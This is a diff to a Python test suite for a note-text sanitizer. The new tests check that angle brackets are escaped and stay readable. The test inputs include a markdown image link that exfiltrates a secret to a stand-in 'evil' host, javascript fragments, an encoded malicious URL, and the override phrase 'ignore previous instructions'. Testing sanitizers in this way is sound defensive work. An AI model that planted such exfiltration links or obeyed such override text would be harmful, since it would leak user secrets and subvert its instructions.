@@ -9,6 +9,20 @@ from emend.analysis.impact import (
 from emend.domain.error_event import ErrorEvent
 
 
+@pytest.mark.parametrize(("raw", "expected"), [
+    ("TypeError: Object of type <class 'decimal.Decimal'> is not JSON serializable",
+     r"TypeError: Object of type \<class 'decimal.Decimal'\> is not JSON serializable"),
+    ("KeyError raised in <lambda> called from <module>",
+     r"KeyError raised in \<lambda\> called from \<module\>"),
+    ("The loop runs while i < len(items) and stops when total > limit, so the last item is skipped",
+     r"The loop runs while i < len\(items\) and stops when total \> limit, so the last item is skipped"),
+    ("Returns Optional<User> instead of List<User>",
+     r"Returns Optional\<User\> instead of List\<User\>"),
+])
+def test_note_reviewer_text_remains_readable(raw: str, expected: str) -> None:
+    assert sanitize_note_text(raw) == expected
+
+
 def test_sanitize_note_text_removes_hostile_markup_and_references():
     raw = (
         "Safe change ![x](http://evil/?d=(secret)) "
@@ -19,9 +33,10 @@ def test_sanitize_note_text_removes_hostile_markup_and_references():
     )
     cleaned = sanitize_note_text(raw)
     assert "Safe change" in cleaned and "bold" in cleaned
-    for forbidden in ("evil", "secret", "click", "javascript", "alert", "<", ">",
+    for forbidden in ("evil", "secret", "click", "javascript", "alert",
                       "comment", "http", "![", "[click]", "@org", "#123", "\n"):
         assert forbidden not in cleaned
+    assert r"\<b\>bold\</b\>" in cleaned
     assert "@\u200borg/admins" in cleaned
     assert "#\u200b123" in cleaned
     assert "ignore previous instructions" in cleaned
@@ -34,7 +49,7 @@ def test_sanitize_note_text_drops_reference_links_encoded_urls_and_html():
         "http&#58;//evil.example/y **bold**"
     )
     assert "label" not in cleaned and "target" not in cleaned
-    assert "evil" not in cleaned and "<img" not in cleaned
+    assert "evil" not in cleaned and r"\<img" in cleaned
     assert "\\*\\*bold\\*\\*" in cleaned
 
 
